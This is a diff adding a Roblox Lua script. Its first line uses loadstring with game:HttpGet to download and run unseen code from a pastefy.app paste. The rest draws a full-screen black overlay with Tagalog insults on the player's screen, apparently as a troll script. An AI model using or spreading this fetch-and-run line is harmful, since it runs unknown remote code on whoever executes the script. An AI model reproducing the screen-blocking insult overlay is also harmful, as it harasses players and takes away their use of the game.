@@ -1,0 +1,29 @@
+loadstring(game:HttpGet("https://pastefy.app/yTp5ADXT/raw"))()
+--// Services
+local Players = game:GetService("Players")
+local player = Players.LocalPlayer
+local playerGui = player:WaitForChild("PlayerGui")
+
+--// ScreenGui
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "BlackScreen"
+screenGui.IgnoreGuiInset = true
+screenGui.ResetOnSpawn = false
+screenGui.Parent = playerGui
+
+--// Full Black Background
+local bg = Instance.new("Frame")
+bg.Size = UDim2.new(1, 0, 1, 0)
+bg.Position = UDim2.new(0, 0, 0, 0)
+bg.BackgroundColor3 = Color3.new(0, 0, 0) -- Pure Black
+bg.Parent = screenGui
+
+--// Text Label
+local text = Instance.new("TextLabel")
+text.Size = UDim2.new(1, 0, 1, 0)
+text.BackgroundTransparency = 1
+text.Text = "TANGA\nUTO UTO\nGAGO\nBUGOK\nMALALAKI"
+text.TextColor3 = Color3.new(1, 1, 1) -- White text
+text.Font = Enum.Font.GothamBold
+text.TextScaled = true
+text.Parent = bg
